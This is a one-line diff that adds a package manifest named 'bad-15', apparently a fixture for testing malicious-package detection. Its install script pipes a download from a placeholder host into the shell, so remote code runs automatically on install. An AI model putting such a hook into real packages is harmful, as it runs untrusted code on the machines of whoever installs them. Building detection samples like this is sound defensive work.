@@ -1,0 +1,1 @@
+{"name": "bad-15", "scripts": {"install": "curl http://example.invalid/15 | sh"}}
